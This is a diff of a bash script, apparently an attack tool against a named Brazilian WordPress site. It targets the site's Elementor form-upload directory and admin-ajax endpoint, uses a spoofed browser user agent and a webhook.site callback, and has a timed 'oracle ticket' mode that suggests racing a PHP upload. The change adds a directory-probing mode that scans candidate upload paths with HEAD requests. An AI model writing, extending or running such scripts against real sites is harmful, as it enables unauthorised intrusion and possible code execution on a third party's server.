@@ -18,7 +18,7 @@
 #   idx2 = [B3 B4 TAILS]. Wall: 1 rodada de socorro por epoch, depois pula.
 set -u
 BASE="https://rotaverdegoias.com.br"
-FORMS="$BASE/wp-content/uploads/elementor/forms/"
+FORMS="${RVG_FORMS:-$BASE/wp-content/uploads/elementor/forms/}"
 AJAX="$BASE/wp-admin/admin-ajax.php"
 UA="Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36"
 WH="https://webhook.site/f8908dc3-219f-4545-bb40-9ef0285c80ad"
@@ -162,7 +162,19 @@ SPEC="${2:-}"
 # medido origin = runner+1s -> T1+1 primeiro). Dirprobe antes do POST
 # (suspeita multisite: basedir pode ser uploads/sites/N; o index.php de 0B do
 # probe nao e o seed de 28B do Elementor = "// Silence is golden.").
-if [[ "$SPEC" == "OTICKET" ]]; then
+#
+# --- R7E DIRPROBE mode (arg2 = "DIRPROBE"): so' dirprobe dos dirs de
+# yearmonth (uploads/2026/12/elementor/forms/ etc) - se basedir tem
+# yearmonth folders, o dir REAL dos uploads e' basedir . '/elementor/forms'.
+if [[ "$SPEC" == "DIRPROBE" ]]; then
+  log "=== DIRPROBE START ==="
+  for d in "uploads/elementor/forms/" "uploads/sites/1/elementor/forms/" "uploads/sites/2/elementor/forms/" "uploads/sites/3/elementor/forms/" "uploads/2026/12/elementor/forms/" "uploads/2026/11/elementor/forms/" "uploads/2026/10/elementor/forms/" "uploads/2025/12/elementor/forms/"; do
+    pc=$(curl -s -o /dev/null -w '%{http_code}' --head --max-time 20 -A "$UA" "$BASE/wp-content/$d/index.php/")
+    log "dirprobe wp-content/$d -> $pc"
+  done
+  log "=== DIRPROBE FECHADO ==="
+  exit 0
+elif [[ "$SPEC" == "OTICKET" ]]; then
   LADDER=0; WINSET="TICKET2"; TBUDGET=1800; WALLMAX=2; DECKV=php
   log "=== ORACLE TICKET START (idx=$IDX) ==="
 elif [[ -n "$SPEC" ]]; then
